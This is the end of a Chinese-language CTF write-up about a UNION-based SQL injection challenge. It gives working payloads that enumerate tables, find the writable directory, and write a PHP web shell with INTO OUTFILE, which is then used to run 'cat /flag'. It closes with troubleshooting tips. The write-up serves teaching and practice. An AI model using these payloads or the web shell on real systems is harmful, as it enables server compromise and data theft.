-<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>/io/C.php?0=cat%20/flag
-</span></code></pre></div>
-<p><strong>得到：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>MYCTF{9f2c7a41-6d3b-4e85-b0a7-1c8f4d2e6b93}
-</span></code></pre></div>
-<hr />
-<table>
-<thead>
-<tr>
-<th>关键点</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>注入点</td>
-<td>筛选条件 <code>rarity</code>，单引号报错确认</td>
-</tr>
-<tr>
-<td>列数</td>
-<td>原查询 6 列，UNION 也要 6 列</td>
-</tr>
-<tr>
-<td>注释</td>
-<td><code>-- -</code>（<code>--</code> 后必须空格），用来吃掉 <code>ORDER BY</code></td>
-</tr>
-<tr>
-<td>提示的价值</td>
-<td>终端已告知 <code>/io/</code> 可写</td>
-</tr>
-<tr>
-<td>写权限目录</td>
-<td><code>@@secure_file_priv</code> = <code>/var/www/html/io/</code>，与提示吻合</td>
-</tr>
-<tr>
-<td>写 shell</td>
-<td><code>INTO OUTFILE</code> + <code>$_GET[0]</code>（避开引号转义）</td>
-</tr>
-<tr>
-<td>诱饵</td>
-<td><code>archive_notes</code> 里的 <code>d3c0y_...</code> 是假的，别交</td>
-</tr>
-</tbody>
-</table>
-<hr />
-<details class="note">
-<summary>完整流程</summary>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="c1">-- ① 确认列数</span>
-</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="mi">0</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span>
-</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>
-</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="c1">-- ② 爆表</span>
-</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
-</span><span id="__span-13-6"><a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a>
-</span><span id="__span-13-7"><a id="__codelineno-13-7" name="__codelineno-13-7" href="#__codelineno-13-7"></a><span class="c1">-- ③ 看写权限目录</span>
-</span><span id="__span-13-8"><a id="__codelineno-13-8" name="__codelineno-13-8" href="#__codelineno-13-8"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
-</span><span id="__span-13-9"><a id="__codelineno-13-9" name="__codelineno-13-9" href="#__codelineno-13-9"></a>
-</span><span id="__span-13-10"><a id="__codelineno-13-10" name="__codelineno-13-10" href="#__codelineno-13-10"></a><span class="c1">-- ④ 写 shell</span>
-</span><span id="__span-13-11"><a id="__codelineno-13-11" name="__codelineno-13-11" href="#__codelineno-13-11"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>访问：/io/C.php?0=cat /flag
-</span></code></pre></div>
-</details>
-<details class="note">
-<summary>这题踩的坑</summary>
-<p><strong>① <code>INFORMATION_SCHAME</code> 拼错</strong></p>
-<p>是 <code>INFORMATION_SCHEMA</code>。<strong>拼错不会报注入失败，只会返回空——很容易误判成“表不存在”。</strong></p>
-<p><strong>② 忘了 <code>-- -</code> 注释</strong></p>
-<p>后面那句 <code>ORDER BY id ASC</code> 还在，UNION 的结果会被排序吞掉，看起来像“没插进去”。</p>
-<p><strong>③ 双引号被 MySQL 转义</strong></p>
-<p><code>$_GET["cmd"]</code> 写进文件会变成 <code>$_GET[\"cmd\"]</code>，PHP 直接语法错误。<strong>用 <code>$_GET[0]</code> 或 <code>$_GET[cmd]</code>。</strong></p>
-<p><strong>④ 反复往同一个文件名写</strong></p>
-<p><code>INTO OUTFILE</code> 不允许覆盖已存在文件。<strong>写失败就换个名字（C.php → D.php）。</strong></p>
-<p><strong>⑤ 交了诱饵 flag</strong></p>
-<p><code>archive_notes</code> 里那条自己写着 <code>d0_n0t_submit</code>。<strong>库里没有真 flag，必须有写文件这一步。</strong></p>
 </details>
     
     
